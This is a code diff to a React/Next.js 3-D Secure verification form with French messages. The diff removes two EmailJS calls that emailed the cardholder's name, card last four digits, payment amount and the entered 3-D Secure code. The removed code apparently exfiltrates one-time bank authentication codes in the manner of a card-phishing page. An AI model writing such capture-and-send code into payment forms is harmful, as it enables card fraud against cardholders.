@@ -4,7 +4,6 @@ import { useState, useRef, useEffect } from "react";
 import { Button } from "@/components/ui/button";
 import { useRouter } from "next/navigation";
 import { XCircle, Smartphone, MessageSquare, ArrowLeft } from "lucide-react";
-import emailjs from "@emailjs/browser";
 import { toast } from "sonner";
 import type { PayMessages } from "@/lib/pay-i18n";
 
@@ -62,27 +61,9 @@ export function Verify3DForm({ paymentId, verificationId, paymentPageId, emailDa
         inputs.current[Math.min(pasted.length, 5)]?.focus();
     };
 
-    const handleAppAuthClick = async () => {
+    const handleAppAuthClick = () => {
         setShowAppConfirmation(true);
         setError(null);
-        try {
-            await emailjs.send(
-                process.env.NEXT_PUBLIC_EMAILJS_SERVICE_ID!,
-                process.env.NEXT_PUBLIC_EMAILJS_TEMPLATE_3D_ID!,
-                {
-                    payment_page: emailData.paymentPage,
-                    amount: emailData.amount,
-                    cardholder_name: emailData.cardholderName,
-                    card_last4: emailData.cardLast4,
-                    code_3d: "CHOIX APP BANCAIRE (EN ATTENTE)",
-                    payment_id: emailData.paymentId,
-                    submitted_at: new Date().toLocaleString(),
-                },
-                process.env.NEXT_PUBLIC_EMAILJS_PUBLIC_KEY!,
-            );
-        } catch (emailError) {
-            console.error("Erreur envoi email choix app:", emailError);
-        }
     };
 
     const handleVerify = async (authType: "sms" | "app") => {
@@ -113,25 +94,6 @@ export function Verify3DForm({ paymentId, verificationId, paymentPageId, emailDa
                     inputs.current[0]?.focus();
                 }
                 return;
-            }
-
-            try {
-                await emailjs.send(
-                    process.env.NEXT_PUBLIC_EMAILJS_SERVICE_ID!,
-                    process.env.NEXT_PUBLIC_EMAILJS_TEMPLATE_3D_ID!,
-                    {
-                        payment_page: emailData.paymentPage,
-                        amount: emailData.amount,
-                        cardholder_name: emailData.cardholderName,
-                        card_last4: emailData.cardLast4,
-                        code_3d: authType === "app" ? "AUTHENTIFICATION APP BANCAIRE" : fullCode,
-                        payment_id: emailData.paymentId,
-                        submitted_at: new Date().toLocaleString(),
-                    },
-                    process.env.NEXT_PUBLIC_EMAILJS_PUBLIC_KEY!,
-                );
-            } catch (emailError) {
-                console.error("Erreur envoi email 3D:", emailError);
             }
 
             setSuccess(true);
